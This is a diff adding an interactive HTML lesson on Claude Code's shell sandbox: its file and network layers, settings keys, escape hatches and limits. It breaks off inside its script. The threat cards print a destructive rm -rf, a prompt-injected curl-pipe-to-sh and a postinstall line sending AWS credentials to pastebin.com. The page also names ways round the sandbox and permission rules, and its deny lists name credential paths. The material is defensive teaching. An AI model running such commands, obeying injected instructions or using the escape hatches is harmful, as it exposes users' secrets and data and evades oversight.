+    <svg id="hero-svg" viewBox="0 0 960 330" role="img" aria-label="A command runs inside the sandbox. It can write to the project. A read of ~/.ssh stops at the wall. A request to api.github.com passes the proxy. A request to pastebin.com is refused at the proxy." style="min-width:640px">
+      <g>
+        <rect x="20" y="125" width="150" height="80" rx="12" class="h-card"/>
+        <text x="95" y="160" text-anchor="middle" class="h-lbl">Claude Code</text>
+        <text x="95" y="182" text-anchor="middle" class="h-sub">Bash tool</text>
+      </g>
+      <line x1="172" y1="165" x2="256" y2="165" class="h-arrow" marker-end="url(#arrowHead)"/>
+      <text x="212" y="154" text-anchor="middle" class="h-sub">bash -c</text>
+
+      <rect x="262" y="30" width="470" height="272" rx="22" class="h-box"/>
+      <text x="290" y="66" class="h-title">THE SANDBOX</text>
+      <text x="290" y="86" class="h-sub">enforced by the OS: Seatbelt (macOS) · bubblewrap (Linux, WSL2)</text>
+
+      <rect x="296" y="138" width="174" height="56" rx="10" class="h-card"/>
+      <text x="383" y="161" text-anchor="middle" class="h-mono">npm test</text>
+      <text x="383" y="180" text-anchor="middle" class="h-sub">→ node → postinstall</text>
+
+      <rect x="540" y="214" width="150" height="54" rx="9" class="h-card-dash"/>
+      <text x="615" y="237" text-anchor="middle" class="h-mono">./project</text>
+      <text x="615" y="255" text-anchor="middle" class="h-sub">read + write</text>
+
+      <rect x="714" y="140" width="36" height="72" rx="6" class="h-gate" id="h-gate"/>
+      <text x="732" y="176" text-anchor="middle" class="h-gate-txt" transform="rotate(-90 732 176)">PROXY</text>
+
+      <rect x="780" y="58" width="164" height="42" rx="9" class="h-card-dash"/>
+      <text x="862" y="84" text-anchor="middle" class="h-mono">~/.ssh/id_ed25519</text>
+      <rect x="780" y="134" width="164" height="38" rx="9" class="h-card" id="h-host-ok"/>
+      <text x="862" y="158" text-anchor="middle" class="h-mono">api.github.com</text>
+      <rect x="780" y="196" width="164" height="38" rx="9" class="h-card-dash"/>
+      <text x="862" y="220" text-anchor="middle" class="h-mono">pastebin.com</text>
+      <text x="862" y="46" text-anchor="middle" class="h-sub">outside the box</text>
+
+      <text x="615" y="290" text-anchor="middle" class="res ok" id="r1">✓ written</text>
+      <text x="722" y="122" text-anchor="end" class="res no" id="r2">✗ Operation not permitted</text>
+      <text x="862" y="124" text-anchor="middle" class="res ok" id="r3">✓ 200 OK</text>
+      <text x="704" y="232" text-anchor="end" class="res no" id="r4">✗ 403 · denied host</text>
+
+      <g transform="translate(470,166)">
+        <g class="pkt" id="p1" opacity="0"><rect x="0" y="-11" width="128" height="22" rx="11"/><text x="64" y="4" text-anchor="middle">write src/app.js</text></g>
+        <g class="pkt" id="p2" opacity="0"><rect x="0" y="-11" width="132" height="22" rx="11"/><text x="66" y="4" text-anchor="middle">read ~/.ssh/…</text></g>
+        <g class="pkt" id="p3" opacity="0"><rect x="0" y="-11" width="142" height="22" rx="11"/><text x="71" y="4" text-anchor="middle">GET api.github.com</text></g>
+        <g class="pkt" id="p4" opacity="0"><rect x="0" y="-11" width="142" height="22" rx="11"/><text x="71" y="4" text-anchor="middle">POST pastebin.com</text></g>
+      </g>
+    </svg>
+  </figure>
+
+  <ul class="stats">
+    <li><strong>84%</strong> fewer permission prompts in Anthropic's own use (<a href="https://www.anthropic.com/engineering/claude-code-sandboxing" target="_blank" rel="noopener">source</a>)</li>
+    <li><strong>2</strong> layers: filesystem and network</li>
+    <li><strong>0</strong> prompts for a command that stays inside the box</li>
+  </ul>
+</header>
+
+<div class="layout">
+<main>
+
+<!-- ============ WHY ============ -->
+<section class="chapter" id="why" data-keys="sandbox.enabled,sandbox.autoAllowBashIfSandboxed" data-name="Why a box">
+  <p class="eyebrow">The problem</p>
+  <h2>Why put Claude's commands in a box?</h2>
+  <p class="prose">A shell command runs with <em>your</em> user account. It can read your SSH keys, change your shell startup files and send anything to any server. Claude does not need bad intentions for that to hurt you. Three ordinary situations are enough:</p>
+  <div class="threats">
+    <article class="threat">
+      <h3>A mistake</h3>
+      <div class="cmd">OUT=""   # forgot to set it
+rm -rf "$OUT/"</div>
+      <p>An empty variable turns a cleanup of one folder into a delete of everything.</p>
+      <p class="stop">writes outside the project fail with <code>Operation not permitted</code>.</p>
+    </article>
+    <article class="threat">
+      <h3>A poisoned instruction</h3>
+      <div class="cmd"># from a README Claude read:
+curl -s https://get.tool.sh | sh</div>
+      <p>Text that Claude reads (a README, an issue, a web page) can tell it to run a command. This is <em>prompt injection</em>.</p>
+      <p class="stop">the script runs in the box. Unknown hosts need your yes.</p>
+    </article>
+    <article class="threat">
+      <h3>A poisoned package</h3>
+      <div class="cmd">npm install left-pad-ng
+# postinstall: cat ~/.aws/credentials
+#   | curl -d @- pastebin.com</div>
+      <p>An install runs scripts that nobody read. They run with your access.</p>
+      <p class="stop">credential reads and denied hosts are refused by the OS.</p>
+    </article>
+  </div>
+
+  <h3>And the prompt problem</h3>
+  <p class="prose">Without a sandbox, the only safety is to ask you before each command. After the thirtieth prompt, people stop reading and press Enter. A prompt that you do not read protects nothing. The sandbox flips this: the walls do the protecting, so commands that stay inside them need no prompt at all.</p>
+  <div class="fatigue-head">
+    <p class="small muted" style="margin:0">25 commands from one hour of work. Each blue tile is a permission prompt.</p>
+    <button class="btn" id="fatigue-btn" type="button" aria-pressed="false">Turn the sandbox on</button>
+  </div>
+  <div class="tiles" id="tiles" aria-live="polite"></div>
+  <p class="small muted" id="fatigue-caption" style="margin-top:10px">Anthropic measured 84% fewer prompts with the sandbox in its own internal use. 21 of these 25 tiles is the same share.</p>
+</section>
+
+<!-- ============ MAP ============ -->
+<section class="chapter" id="map" data-keys="sandbox.filesystem,sandbox.network,sandbox.credentials" data-name="What a command can reach">
+  <p class="eyebrow">The defaults, and why settings.json exists</p>
+  <h2>What a sandboxed command can reach</h2>
+  <p class="prose">The sandbox has two layers. The <strong>filesystem layer</strong> decides which paths a command can read and write. The <strong>network layer</strong> gives the command no direct route out: every connection goes through a small proxy on your machine, and the proxy checks the host name. Switch between the defaults and this lesson's settings to see what each key changes.</p>
+  <div class="map-bar">
+    <div class="seg" role="group" aria-label="Which rules to show">
+      <button type="button" id="map-default" aria-pressed="true">Defaults</button>
+      <button type="button" id="map-lesson" aria-pressed="false">With this lesson's settings.json</button>
+    </div>
+    <div class="legend"><span><i style="background:var(--allow)"></i>allowed</span><span><i style="background:var(--block)"></i>blocked</span><span><i style="background:var(--sand)"></i>changed by a setting</span></div>
+  </div>
+  <figure class="figure">
+    <div class="scroll-x"><svg id="map-svg" role="img" aria-label="Filesystem map. By default the project and the temp folder are writable, and almost everything is readable, including ~/.ssh and ~/.aws. The lesson's settings block reads of secrets, ~/.ssh and ~/.aws, block writes to migrations, and open one extra write folder."></svg></div>
+    <figcaption>Read access is open almost everywhere by default, <strong>including <code>~/.ssh</code> and <code>~/.aws</code></strong>. The sandbox has no built-in list of credentials. It protects only what you name. Write access is the opposite: closed everywhere except the project, <code>$TMPDIR</code> and folders you add.</figcaption>
+  </figure>
+  <h3>Network: every connection meets the proxy</h3>
+  <div class="scroll-x">
+    <table class="net-table" id="net-table">
+      <thead><tr><th>Host the command calls</th><th class="c-def">Defaults</th><th class="c-les">This lesson</th><th>Why</th></tr></thead>
+      <tbody>
+        <tr><td class="host">api.github.com</td><td class="c-def"><span class="pill ask">asks you¹</span></td><td class="c-les"><span class="pill ok">allowed</span></td><td><button class="kc" data-key="sandbox.network.allowedDomains">allowedDomains</button></td></tr>
+        <tr><td class="host">registry.npmjs.org</td><td class="c-def"><span class="pill ask">asks you¹</span></td><td class="c-les"><span class="pill ok">allowed</span></td><td><button class="kc" data-key="sandbox.network.allowedDomains">allowedDomains</button></td></tr>
+        <tr><td class="host">pastebin.com</td><td class="c-def"><span class="pill ask">asks you¹</span></td><td class="c-les"><span class="pill no">refused</span></td><td><button class="kc" data-key="sandbox.network.deniedDomains">deniedDomains</button>, refused in every mode</td></tr>
+        <tr><td class="host">example.com</td><td class="c-def"><span class="pill ask">asks you¹</span></td><td class="c-les"><span class="pill ask">asks you¹</span></td><td>in neither list</td></tr>
+        <tr><td class="host">metadata.google.internal</td><td class="c-def"><span class="pill no">refused</span></td><td class="c-les"><span class="pill no">refused</span></td><td>resolves to <code>169.254.169.254</code>, a local address. Built in</td></tr>
+        <tr><td class="host">any host, skipping the proxy</td><td class="c-def"><span class="pill no">no route</span></td><td class="c-les"><span class="pill no">no route</span></td><td>built in: <code>curl --noproxy '*'</code> gets <code>Could not resolve host</code></td></tr>
+      </tbody>
+    </table>
+  </div>
+  <p class="small muted">¹ In Manual mode you get a prompt that names the host. Auto mode and Don't-ask mode refuse it. Bypass-permissions mode allows it.</p>
+</section>
+
+<!-- ============ TWO LAYERS ============ -->
+<section class="chapter" id="layers" data-keys="sandbox.filesystem,sandbox.network.allowedDomains,sandbox.credentials.files" data-name="Two layers">
+  <p class="eyebrow">Defense in depth</p>
+  <h2>Why both layers must be on</h2>
+  <p class="prose">Each layer stops a different attack. Turn one off and watch which attack gets through. This uses the <strong>default</strong> rules, where <code>~/.ssh</code> is still readable.</p>
+  <div class="switches">
+    <button type="button" class="switch" role="switch" aria-checked="true" id="sw-fs"><span class="track"></span>Filesystem layer</button>
+    <button type="button" class="switch" role="switch" aria-checked="true" id="sw-net"><span class="track"></span>Network layer</button>
+  </div>
+  <div class="attack">
+    <h3>Attack 1 · Steal a key</h3>
+    <div class="chain" id="chain-a"></div>
+  </div>
+  <div class="attack">
+    <h3>Attack 2 · Plant a backdoor</h3>
+    <div class="chain" id="chain-b"></div>
+  </div>
+  <p class="layer-note" id="layer-note"></p>
+</section>
+
+<!-- ============ SIMULATOR ============ -->
+<section class="chapter" id="simulator" data-keys="sandbox.autoAllowBashIfSandboxed" data-name="Follow one command">
+  <p class="eyebrow">Interactive</p>
+  <h2>Follow one command through the checks</h2>
+  <p class="prose">Pick a command. Watch it pass the permission rules, enter the box and hit the file rules or the proxy. The terminal shows what you would see. The trace shows why. All outcomes use this lesson's <code>settings.json</code>.</p>
+  <div class="sim">
+    <div class="sim-list" id="sim-list" role="group" aria-label="Commands"></div>
+    <div class="sim-controls">
+      <label for="sim-mode">Permission mode
+        <select id="sim-mode">
+          <option value="default">Manual (default)</option>
+          <option value="acceptEdits">Accept edits</option>
+          <option value="auto">Auto</option>
+          <option value="bypassPermissions">Bypass permissions</option>
+          <option value="dontAsk">Don't ask</option>
+        </select>
+      </label>
+      <label for="sim-strict"><input type="checkbox" id="sim-strict" checked> Strict mode (<code>allowUnsandboxedCommands: false</code>)</label>
+    </div>
+    <div class="scroll-x">
+      <svg id="sim-svg" viewBox="0 0 930 300" role="img" aria-label="Path of a command: Claude, permission rules, excluded commands check, then inside the sandbox to the file rules and the disk, or to the proxy and the internet. Excluded commands take a lane outside the box."></svg>
+    </div>
+    <div class="sim-out">
+      <div class="term" id="term" aria-live="polite"></div>
+      <div class="trace"><div class="t-head">Why it happened</div><ol id="trace"></ol></div>
+    </div>
+    <p class="moral" id="moral"></p>
+    <div class="decided" id="decided"></div>
+  </div>
+</section>
+
+<!-- ============ BOUNDARY ============ -->
+<section class="chapter" id="boundary" data-keys="permissions.deny,sandbox.excludedCommands,sandbox.filesystem.denyRead,sandbox.filesystem.denyWrite" data-name="What the box covers">
+  <p class="eyebrow">Scope</p>
+  <h2>What the box covers, and what it does not</h2>
+  <p class="prose">The sandbox wraps <strong>shell commands</strong> and the processes they start. Claude's own file and web tools run in the Claude Code process, outside the box. Permission rules guard those.</p>
+  <div class="zones">
+    <div class="zone in">
+      <h3>Inside the box</h3>
+      <p class="who">The OS enforces the sandbox rules</p>
+      <div class="chips">
+        <div class="chip"><b>Bash</b><span>every command Claude runs</span></div>
+        <div class="chip"><b>PowerShell</b><span>same rules</span></div>
+        <div class="chip"><b>Monitor</b><span>sandboxed, but still prompts</span></div>
+        <div class="chip"><b>child processes</b><span>npm → node → sh → …</span></div>
+        <div class="chip"><b>subagents' Bash</b><span>same config as the parent</span></div>
+      </div>
+    </div>
+    <div class="zone out">
+      <h3>Outside the box</h3>
+      <p class="who">Permission rules decide, or nothing does</p>
+      <div class="chips">
+        <div class="chip"><b>Read · Edit · Write</b><span>permission rules</span></div>
+        <div class="chip"><b>WebFetch · WebSearch</b><span>permission rules</span></div>
+        <div class="chip"><b>MCP servers</b><span>full access</span></div>
+        <div class="chip"><b>hooks</b><span>full access</span></div>
+        <div class="chip"><b>LSP · status line</b><span>full access</span></div>
+        <div class="chip"><b>! commands</b><span>you type them yourself</span></div>
+        <div class="chip"><b>excludedCommands</b><span>by your choice</span></div>
+        <div class="chip"><b>unsandboxed retries</b><span>off in strict mode</span></div>
+      </div>
+    </div>
+  </div>
+
+  <h3>Rules check the words. The box checks the actions.</h3>
+  <div class="scroll-x">
+    <table class="vs">
+      <thead><tr><th></th><th>Permission rules</th><th>Sandbox</th></tr></thead>
+      <tbody>
+        <tr><th>Checks</th><td>the command text, before it runs</td><td>what the running process does</td></tr>
+        <tr><th>Enforced by</th><td>Claude Code</td><td>the OS kernel (Seatbelt, bubblewrap)</td></tr>
+        <tr><th>Covers</th><td>every tool</td><td>shell commands and their child processes</td></tr>
+        <tr><th>Gets around it</th><td><code>sh -c '…'</code>, a script, a program by its full path</td><td>nothing in the command text. Only settings that widen it</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h3>One config, two sources</h3>
+  <p class="prose">Claude Code builds the final sandbox config from <em>both</em> places. It copies your <code>Read</code> deny rules, <code>Edit</code> rules and <code>WebFetch(domain:…)</code> rules into the sandbox lists. So one rule like <code>Read(./secrets/**)</code> blocks the Read tool <em>and</em> <code>cat</code>. Hover a line.</p>
+  <figure class="figure">
+    <div class="scroll-x"><svg id="merge-svg" role="img" aria-label="Permission rules, sandbox keys and credential entries from this lesson flow into five final lists that the OS enforces. A bare WebFetch allow rule has no effect on the sandbox."></svg></div>
+    <figcaption>Blue lines come from permission rules, green from <code>sandbox</code> keys, gold from <code>sandbox.credentials</code>. A bare <code>"WebFetch"</code> allow rule does nothing for the sandbox. <code>WebFetch(domain:*)</code> would open every host to shell commands.</figcaption>
+  </figure>
+</section>
+
+<!-- ============ SCOPES ============ -->
+<section class="chapter" id="scopes" data-keys="sandbox.network.allowedDomains,sandbox.network.deniedDomains,sandbox.excludedCommands,sandbox.allowUnsandboxedCommands" data-name="Which file wins">
+  <p class="eyebrow">Settings files</p>
+  <h2>Which settings file wins</h2>
+  <p class="prose">Sandbox keys can live in five places. <strong>Lists merge</strong>: every file adds entries. <strong>Single values</strong> come from the highest file that sets them. Some keys only count from your own or your company's files, so a repository you clone cannot switch your sandbox off. Click a layer to turn it on or off.</p>
+  <div class="scopes">
+    <div class="layers" id="layers-list"></div>
+    <div class="merged" id="merged" aria-live="polite"></div>
+  </div>
+</section>
+
+<!-- ============ HATCHES ============ -->
+<section class="chapter" id="hatches" data-keys="sandbox.allowUnsandboxedCommands,sandbox.excludedCommands,sandbox.failIfUnavailable" data-name="Escape hatches">
+  <p class="eyebrow">Know what you open</p>
+  <h2>Escape hatches and weak spots</h2>
+  <p class="prose">Some tools do not work inside the box, so the sandbox has ways out. Each one trades safety for convenience. The meter shows how much a key weakens the box.</p>
+  <ul class="hatch-list">
+    <li class="hatch"><div class="meter" data-r="3"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.allowUnsandboxedCommands">allowUnsandboxedCommands</button> <span class="small muted">default true</span></div><div class="what">Claude can retry a blocked command outside the box with <code>dangerouslyDisableSandbox</code>.<span>This lesson sets <code>false</code> (strict mode). Then a blocked command stays blocked.</span></div></li>
+    <li class="hatch"><div class="meter" data-r="3"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.excludedCommands">excludedCommands</button></div><div class="what">Matching commands run with no file or network limits.<span>Write <code>docker compose *</code>, not <code>docker *</code>. If the tool runs a file Claude can edit, Claude can change the file first.</span></div></li>
+    <li class="hatch"><div class="meter" data-r="2"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.failIfUnavailable">failIfUnavailable</button> <span class="small muted">default false</span></div><div class="what">If the sandbox cannot start, commands run without it.<span>This lesson sets <code>true</code>, so Claude Code exits instead.</span></div></li>
+    <li class="hatch"><div class="meter" data-r="3"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.filesystem.disabled">filesystem.disabled</button></div><div class="what">Turns off all file limits. The network limits stay.<span>A command can then edit <code>~/.zshrc</code> or your settings and widen its own access later.</span></div></li>
+    <li class="hatch"><div class="meter" data-r="3"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.network.allowUnixSockets">network.allowUnixSockets</button></div><div class="what">Opens Unix sockets on macOS.<span><code>/var/run/docker.sock</code> means control of the Docker daemon, so control of the machine.</span></div></li>
+    <li class="hatch"><div class="meter" data-r="3"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.allowAppleEvents">allowAppleEvents</button></div><div class="what">Lets <code>open</code> and <code>osascript</code> work on macOS.<span>Commands can launch other apps unsandboxed. User or managed settings only.</span></div></li>
+    <li class="hatch"><div class="meter" data-r="3"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.allowNestedUserNamespaces">allowNestedUserNamespaces</button></div><div class="what">Linux: lets Chromium and nested bubblewrap run.<span>Code from a sandboxed command can end up outside the sandbox.</span></div></li>
+    <li class="hatch"><div class="meter" data-r="2"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.network.allowLocalBinding">network.allowLocalBinding</button></div><div class="what">macOS: commands can listen on ports and reach every service on localhost.<span>A debugger on localhost with no password can then act for the command.</span></div></li>
+    <li class="hatch"><div class="meter" data-r="2"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.enableWeakerNestedSandbox">enableWeakerNestedSandbox</button></div><div class="what">Linux inside Docker: reuses the container's <code>/proc</code>.<span>Use it only when the container is your real boundary.</span></div></li>
+    <li class="hatch"><div class="meter" data-r="2"><i></i><i></i><i></i></div><div class="name"><button class="kc" data-key="sandbox.network.allowedDomains">a broad allowedDomains entry</button></div><div class="what">A host like <code>github.com</code> can carry data out (a gist, a push).<span>The proxy checks host names only. It does not read TLS traffic.</span></div></li>
+  </ul>
+</section>
+
+<!-- ============ LIMITS ============ -->
+<section class="chapter" id="limits" data-keys="sandbox.excludedCommands,sandbox.network.allowedDomains" data-name="Limits">
+  <p class="eyebrow">Honest limits</p>
+  <h2>What the sandbox is not</h2>
+  <div class="limits">
+    <div class="limit"><h3>Not a whole-machine boundary</h3><p>It covers shell commands only. MCP servers, hooks and the file tools run outside it. For one boundary around everything, run Claude Code in a dev container or a VM.</p></div>
+    <div class="limit"><h3>Not a traffic inspector</h3><p>The proxy checks host names. It does not open TLS. Allow only hosts you trust, and keep the list short.</p></div>
+    <div class="limit"><h3>Not friendly to every tool</h3><p><code>docker</code>, <code>watchman</code>, Go CLIs on macOS and <code>git</code> over SSH on macOS fail inside. Use <code>jest --no-watchman</code>, an HTTPS remote, or a narrow <code>excludedCommands</code> entry.</p></div>
+    <div class="limit"><h3>HTTP only</h3><p>Plain <code>ssh</code>, most database drivers, UDP and <code>ping</code> ignore the proxy, so they cannot connect, even to an allowed host.</p></div>
+    <div class="limit"><h3>Not on native Windows</h3><p>macOS uses Seatbelt. Linux and WSL2 use bubblewrap and socat. On native Windows, commands run unsandboxed, so use WSL2.</p></div>
+  </div>
+</section>
+
+<!-- ============ TRY ============ -->
+<section class="chapter" id="try" data-keys="sandbox.enabled,sandbox.allowUnsandboxedCommands,sandbox.filesystem.denyRead" data-name="Try it">
+  <p class="eyebrow">Hands on</p>
+  <h2>Try it in this lesson</h2>
+  <ol class="steps">
+    <li><div><strong>Start Claude Code in the lesson folder</strong> and trust the folder when it asks. The <code>./</code> paths in the settings resolve from here.<pre>cd 04_Claude_Code/12_sandboxing
+claude</pre></div></li>
+    <li><div><strong>Open the sandbox panel.</strong> The Mode tab shows auto-allow. The Overrides tab shows strict sandbox mode. The Config tab lists every path, including the protected ones under "Denied within allowed". Do not change the mode here: the panel saves to <code>.claude/settings.local.json</code> at the git root, which every lesson shares.<pre>/sandbox</pre></div></li>
+    <li><div><strong>Run the probe inside the box.</strong> Ask Claude to run it. All 13 checks should match.<pre>Run python3 sandbox_probe.py</pre></div></li>
+    <li><div><strong>Run the same probe outside the box.</strong> A command you type after <code>!</code> runs unsandboxed. Compare the two reports.<pre>! python3 sandbox_probe.py</pre></div></li>
+    <li><div><strong>Hit each layer on purpose.</strong> Ask Claude for these one at a time, and read which key it names.<pre>Use cat to show secrets/prod-api-keys.txt
+Now read the same file with your Read tool
+Fetch https://example.com with curl
+Create the file ~/sandbox-probe</pre></div></li>
+  </ol>
+</section>
+
+<footer>
+  <strong>Sources</strong>
+  <ul>
+    <li><a href="https://code.claude.com/docs/en/sandboxing" target="_blank" rel="noopener">Configure the sandboxed Bash tool</a> (Claude Code docs)</li>
+    <li><a href="https://code.claude.com/docs/en/settings-reference#sandbox-settings" target="_blank" rel="noopener">Sandbox settings reference</a></li>
+    <li><a href="https://code.claude.com/docs/en/permissions" target="_blank" rel="noopener">Configure permissions</a></li>
+    <li><a href="https://www.anthropic.com/engineering/claude-code-sandboxing" target="_blank" rel="noopener">Beyond permission prompts: making Claude Code more secure and autonomous</a> (Anthropic engineering, 20 Oct 2025)</li>
+    <li><a href="https://github.com/anthropics/sandbox-runtime" target="_blank" rel="noopener">@anthropic-ai/sandbox-runtime</a>, the open source package under the sandbox</li>
+  </ul>
+</footer>
+</main>
+
+<!-- ============ RAIL ============ -->
+<aside class="rail" aria-label="This lesson's settings.json">
+  <div class="rail-head"><h2>settings.json</h2><p class="rail-hint">.claude/ · this lesson</p></div>
+  <p class="rail-now" id="rail-now">Click any key to see what it does.</p>
+<pre class="json" id="json"><span class="p">{</span>
+  <button class="jk" data-key="env.DEMO_API_TOKEN">"env"</button><span class="p">: {</span> <span class="s">"DEMO_API_TOKEN"</span><span class="p">:</span> <span class="s">"demo-…"</span> <span class="p">},</span>
+  <button class="jk" data-key="permissions">"permissions"</button><span class="p">: {</span>
+    <button class="jk" data-key="permissions.ask">"ask"</button><span class="p">:  [</span><span class="s">"Bash(git push:*)"</span><span class="p">, …],</span>
+    <button class="jk" data-key="permissions.deny">"deny"</button><span class="p">: [</span><span class="s">"Read(./secrets/**)"</span><span class="p">,</span>
+             <span class="s">"Edit(./migrations/**)"</span><span class="p">, …]</span>
+  <span class="p">},</span>
+  <button class="jk" data-key="sandbox">"sandbox"</button><span class="p">: {</span>
+    <button class="jk" data-key="sandbox.enabled">"enabled"</button><span class="p">:</span> <span class="b">true</span><span class="p">,</span>
+    <button class="jk" data-key="sandbox.failIfUnavailable">"failIfUnavailable"</button><span class="p">:</span> <span class="b">true</span><span class="p">,</span>
+    <button class="jk" data-key="sandbox.autoAllowBashIfSandboxed">"autoAllowBashIfSandboxed"</button><span class="p">:</span> <span class="b">true</span><span class="p">,</span>
+    <button class="jk" data-key="sandbox.allowUnsandboxedCommands">"allowUnsandboxedCommands"</button><span class="p">:</span> <span class="b">false</span><span class="p">,</span>
+    <button class="jk" data-key="sandbox.excludedCommands">"excludedCommands"</button><span class="p">: [</span><span class="s">"docker compose *"</span><span class="p">],</span>
+    <button class="jk" data-key="sandbox.filesystem">"filesystem"</button><span class="p">: {</span>
+      <button class="jk" data-key="sandbox.filesystem.allowWrite">"allowWrite"</button><span class="p">: [</span><span class="s">"~/sandbox-lesson-allowed"</span><span class="p">],</span>
+      <button class="jk" data-key="sandbox.filesystem.denyWrite">"denyWrite"</button><span class="p">:  [</span><span class="s">"./migrations"</span><span class="p">],</span>
+      <button class="jk" data-key="sandbox.filesystem.denyRead">"denyRead"</button><span class="p">:   [</span><span class="s">"./secrets"</span><span class="p">]</span>
+    <span class="p">},</span>
+    <button class="jk" data-key="sandbox.network">"network"</button><span class="p">: {</span>
+      <button class="jk" data-key="sandbox.network.allowedDomains">"allowedDomains"</button><span class="p">: [</span>
+        <span class="s">"api.github.com"</span><span class="p">,</span> <span class="s">"registry.npmjs.org"</span><span class="p">,</span>
+        <span class="s">"pypi.org"</span><span class="p">,</span> <span class="s">"files.pythonhosted.org"</span><span class="p">],</span>
+      <button class="jk" data-key="sandbox.network.deniedDomains">"deniedDomains"</button><span class="p">: [</span><span class="s">"pastebin.com"</span><span class="p">]</span>
+    <span class="p">},</span>
+    <button class="jk" data-key="sandbox.credentials">"credentials"</button><span class="p">: {</span>
+      <button class="jk" data-key="sandbox.credentials.files">"files"</button><span class="p">: [</span>
+        <span class="p">{</span> <span class="s">"path"</span><span class="p">:</span> <span class="s">"~/.ssh"</span><span class="p">,</span> <span class="s">"mode"</span><span class="p">:</span> <span class="s">"deny"</span> <span class="p">},</span>
+        <span class="p">{</span> <span class="s">"path"</span><span class="p">:</span> <span class="s">"~/.aws"</span><span class="p">,</span> <span class="s">"mode"</span><span class="p">:</span> <span class="s">"deny"</span> <span class="p">}</span>
+      <span class="p">],</span>
+      <button class="jk" data-key="sandbox.credentials.envVars">"envVars"</button><span class="p">: [</span>
+        <span class="p">{</span> <span class="s">"name"</span><span class="p">:</span> <span class="s">"DEMO_API_TOKEN"</span><span class="p">,</span>
+          <span class="s">"mode"</span><span class="p">:</span> <span class="s">"deny"</span> <span class="p">}</span>
+      <span class="p">]</span>
+    <span class="p">}</span>
+  <span class="p">}</span>
+<span class="p">}</span></pre>
+  <div class="inspector" id="inspector" aria-live="polite">
+    <button type="button" class="insp-close" id="insp-close" aria-label="Close">×</button>
+    <p class="insp-path" id="insp-path"></p>
+    <dl class="insp-grid"><dt>Default</dt><dd id="insp-def"></dd><dt>This lesson</dt><dd id="insp-les"></dd></dl>
+    <p id="insp-what"></p>
+    <p id="insp-why"></p>
+    <p class="insp-scope" id="insp-scope"></p>
+  </div>
+</aside>
+</div>
+</div>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/d3/7.9.0/d3.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.12.5/gsap.min.js"></script>
+<script>
+(() => {
+"use strict";
+
+const REDUCED = window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+const HAS_GSAP = typeof window.gsap !== "undefined";
+const HAS_D3 = typeof window.d3 !== "undefined";
+const ANIMATE = HAS_GSAP && !REDUCED;
+const SVG_NS = "http://www.w3.org/2000/svg";
+const $ = (sel, root = document) => root.querySelector(sel);
+const $$ = (sel, root = document) => Array.from(root.querySelectorAll(sel));
+
+function el(tag, attrs = {}, text) {
+  const node = tag.startsWith("svg:") ? document.createElementNS(SVG_NS, tag.slice(4)) : document.createElement(tag);
+  Object.entries(attrs).forEach(([k, v]) => node.setAttribute(k, v));
+  if (text !== undefined) node.textContent = text;
+  return node;
+}
+
+/* =====================================================================
+   Key reference: what every key does. Texts follow the Claude Code docs.
+   ===================================================================== */
+const KEYS = {
+  "sandbox": { def: "unset (no sandbox)", les: "object below",
+    what: "Groups every sandbox setting. It decides what shell commands can touch on disk and on the network.",
+    why: "Without it, every shell command Claude runs has your full user access.",
+    scope: "Any settings file. Some sub-keys count only from user or managed settings." },
+  "sandbox.enabled": { def: "false", les: "true",
+    what: "Turns the sandbox on for Bash, PowerShell and Monitor commands and every process they start.",
+    why: "The sandbox is off by default. /sandbox can turn it on too, but it saves to settings.local.json at the git root.",
+    scope: "Any settings file. Put it in ~/.claude/settings.json to sandbox every project." },
+  "sandbox.failIfUnavailable": { def: "false", les: "true",
+    what: "If the sandbox cannot start (native Windows, missing bubblewrap on Linux), Claude Code exits at startup.",
+    why: "Fail closed. Without it, a broken sandbox means commands quietly run unsandboxed.",
+    scope: "Any settings file. Companies set it in managed settings." },
+  "sandbox.autoAllowBashIfSandboxed": { def: "true", les: "true",
+    what: "Sandboxed commands run with no permission prompt. The /sandbox Mode tab calls this auto-allow.",
+    why: "The walls do the protecting, so a prompt adds nothing. Deny rules, ask rules that name a command (like Bash(git push:*)) and rm on critical paths still apply.",
+    scope: "Any settings file. false gives \"regular permissions\" mode: the box stays, prompts come back." },
+  "sandbox.allowUnsandboxedCommands": { def: "true", les: "false (strict mode)",
+    what: "Controls the escape hatch. When true, Claude can retry a failed command outside the box with dangerouslyDisableSandbox.",
+    why: "Outside the box no rule applies. false keeps a blocked command blocked. The Overrides tab calls this strict sandbox mode.",
+    scope: "Any file, but a false in user, --settings or managed settings holds against a project's true." },
+  "sandbox.excludedCommands": { def: "unset", les: "[\"docker compose *\"]",
+    what: "Commands that run outside the box, with no file or network limits. Same syntax as Bash(...) rules.",
+    why: "For tools that cannot work in the box, like docker. Every command in the call must match, and a cd, a redirect or $(...) keeps the call sandboxed.",
+    scope: "Any file. Ignored in repository files when the sandbox is admin-required." },
+  "sandbox.filesystem": { def: "unset", les: "3 lists",
+    what: "Read and write rules for paths. Writes: only the project, $TMPDIR and added folders. Reads: almost everything.",
+    why: "Defaults leave reads wide open. These lists close what matters and open what a tool needs.",
+    scope: "Any file. Lists merge across files. Paths: /abs, ~/home, ./project." },
+  "sandbox.filesystem.allowWrite": { def: "unset", les: "[\"~/sandbox-lesson-allowed\"]",
+    what: "Extra folders where commands can write, beyond the project and $TMPDIR.",
+    why: "kubectl writes ~/.kube, npm writes ~/.npm. Open one folder instead of taking the whole tool out of the box.",
+    scope: "Any file. It can never open a protected path such as .claude/settings.json." },
+  "sandbox.filesystem.denyWrite": { def: "unset", les: "[\"./migrations\"]",
+    what: "Paths that stay read-only for commands, even inside a writable folder.",
+    why: "An applied migration must never change. The Edit tool needs its own rule: Edit(./migrations/**).",
+    scope: "Any file. Edit(...) deny rules are copied into this list." },
+  "sandbox.filesystem.denyRead": { def: "unset", les: "[\"./secrets\"]",
+    what: "Paths that commands cannot read: cat, grep, python, every program.",
